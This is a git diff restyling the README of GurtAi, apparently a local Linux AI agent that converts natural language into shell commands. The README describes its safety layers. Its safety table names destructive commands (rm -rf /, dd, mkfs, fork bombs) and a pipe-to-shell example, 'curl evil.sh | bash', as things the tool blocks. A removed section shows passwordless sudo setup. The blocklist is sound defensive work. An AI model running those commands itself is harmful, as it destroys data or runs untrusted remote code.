@@ -1,17 +1,32 @@
-# GurtAi — Local Linux AI Agent
+<p align="center">
+  <img src="gurtai.jpg" alt="GurtAi" width="600">
+</p>
 
-A privacy-first, local-only Linux assistant that turns natural language into
-safe, executed shell commands. Runs on modest hardware — no cloud, no API key,
-no data leaves your machine.
+<h1 align="center">GurtAi — Local Linux AI Agent</h1>
+
+<p align="center">
+  <b>Natural language → safe shell commands. Fully offline. No cloud. No API key.</b>
+</p>
+
+<p align="center">
+  <img src="https://img.shields.io/badge/license-MIT-blue">
+  <img src="https://img.shields.io/badge/python-3.10%2B-blue">
+  <img src="https://img.shields.io/badge/distro-Arch%20|%20Ubuntu%20|%20Debian%20|%20Fedora-brightgreen">
+  <img src="https://img.shields.io/badge/model-Qwen2.5--1.5B-orange">
+</p>
+
+---
 
 ## Features
 
-- **Natural language → commands**: "install firefox" → `sudo pacman -S firefox`
-- **Multi-distro**: auto-detects Arch, Ubuntu, Debian, Fedora (or set manually)
-- **Multi-language**: query in Arabic, English, or other languages
-- **Rule-based safety layer**: blocks dangerous commands regardless of the model
-- **Confirmation holds**: destructive operations (removals, reboots) wait for your approval
-- **Raw LLM mode**: safety-only mode works without any model (for testing)
+- **Natural language → commands** — "install firefox" → `sudo pacman -S firefox`
+- **Multi-distro** — auto-detects Arch, Ubuntu, Debian, Fedora (or set manually)
+- **Multi-language** — query in Arabic, English, or other languages
+- **Rule-based safety layer** — blocks dangerous commands regardless of the model
+- **Confirmation holds** — destructive operations (removals, reboots) wait for your approval
+- **Raw LLM mode** — safety-only mode works without any model (for testing)
+
+---
 
 ## Quickstart
 
@@ -29,11 +44,13 @@ curl http://localhost:8080/ask \
   -d '{"query": "install firefox"}'
 ```
 
-## Requirements
+Or just run the TUI:
 
-- Python 3.10+
-- ~1 GB disk for the default model (Qwen2.5-1.5B Q4_K_M)
-- CPU with AVX2 (most x86_64 CPUs from 2013+)
+```bash
+gurtai
+```
+
+---
 
 ## Project structure
 
@@ -42,6 +59,8 @@ gurtai/
 ├── server.py             — FastAPI HTTP server with LLM + safety
 ├── safety.py             — Rule-based command safety filter
 ├── client.py             — Python client library for the API
+├── chat.py               — TUI chat interface
+├── gurtai                — One-command launcher (server + TUI)
 ├── eval_suite.py         — 100+ test cases with runner
 ├── requirements.txt      — Python dependencies
 ├── setup.sh              — One-command setup (venv + deps + model)
@@ -49,31 +68,38 @@ gurtai/
 ├── Dockerfile            — Docker image
 ├── docker-compose.yml    — Docker Compose setup
 ├── sudoers-example/      — Passwordless sudo config snippets
+├── gurtai.jpg            — Project logo
 ├── .gitignore
 ├── LICENSE               — MIT
 └── README.md
 ```
 
+---
+
+## Safety architecture
+
+| Layer | What it does |
+|---|---|
+| **System prompt** | Instructs LLM to output valid JSON only, never dangerous commands |
+| **Deny list** | Blocks `rm -rf /`, `dd`, `mkfs`, fork bombs, etc. |
+| **Sudo allowlist** | Only allows `sudo` for approved commands (pacman, systemctl, etc.) |
+| **Pipe-to-shell blocking** | Blocks `curl evil.sh \| bash` |
+| **Root guard** | Refuses to run if the process is root |
+| **Confirmation holds** | Package removals, reboots, service restarts require `/confirm` |
+| **Timeout** | All commands are killed after 30s (configurable) |
+
+---
+
 ## API endpoints
-
-### `GET /health`
-
-Server health and model status.
-
-### `GET /config`
-
-Server configuration — distro, package manager, model path, timeouts.
 
 ### `POST /ask`
 
 Main entry point. Send a natural-language query, get a structured response.
 
-Request:
 ```json
-{"query": "install firefox", "session_id": null}
+{"query": "install firefox"}
 ```
 
-Response:
 ```json
 {
   "action": "command",
@@ -94,25 +120,19 @@ Confirm or cancel a command held for approval.
 {"session_id": "abc123...", "confirm": true}
 ```
 
+### `GET /health`
+
+Server health and model status.
+
+### `GET /config`
+
+Server configuration — distro, package manager, model path, timeouts.
+
 ### `POST /eval`
 
 Get the raw LLM text output (before JSON parsing). Used by the evaluation suite.
 
-```json
-{"query": "install firefox"}
-```
-
-## Safety architecture
-
-| Layer | What it does |
-|---|---|
-| **System prompt** | Instructs LLM to output valid JSON only, never dangerous commands |
-| **Deny list** | Blocks `rm -rf /`, `dd`, `mkfs`, fork bombs, etc. |
-| **Sudo allowlist** | Only allows `sudo` for approved commands (pacman, systemctl, etc.) |
-| **Pipe-to-shell blocking** | Blocks `curl evil.sh \| bash` |
-| **Root guard** | Refuses to run if the process is root |
-| **Confirmation holds** | Package removals, reboots, service restarts require `/confirm` |
-| **Timeout** | All commands are killed after 30s (configurable) |
+---
 
 ## Environment variables
 
@@ -129,6 +149,8 @@ Get the raw LLM text output (before JSON parsing). Used by the evaluation suite.
 | `GURTAI_DISTRO` | `auto` | Force distro (`arch`, `ubuntu`, etc.) |
 | `GURTAI_PKG_MANAGER` | `auto` | Force package manager (`pacman`, `apt`, etc.) |
 
+---
+
 ## Docker
 
 ```bash
@@ -137,38 +159,7 @@ docker compose up
 
 Mount a model file into `./models/gurtai.gguf` or let the setup script download one.
 
-## Evaluation
-
-Run the 100+ test cases without a model (checks suite structure):
-
-```bash
-python eval_suite.py
-```
-
-List all test cases:
-
-```bash
-python eval_suite.py --list
-```
-
-Test against a running server:
-
-```bash
-python eval_suite.py --server
-python eval_suite.py --server=http://localhost:8080
-```
-
-## Passwordless sudo (optional)
-
-For automatic command execution, copy the example sudoers config:
-
-```bash
-sudo cp sudoers-example/gurtai /etc/sudoers.d/gurtai
-sudo chmod 440 /etc/sudoers.d/gurtai
-```
-
-This allows `pacman` and `systemctl` without a password. Package removals
-still require `/confirm` approval via the safety layer.
+---
 
 ## License
 
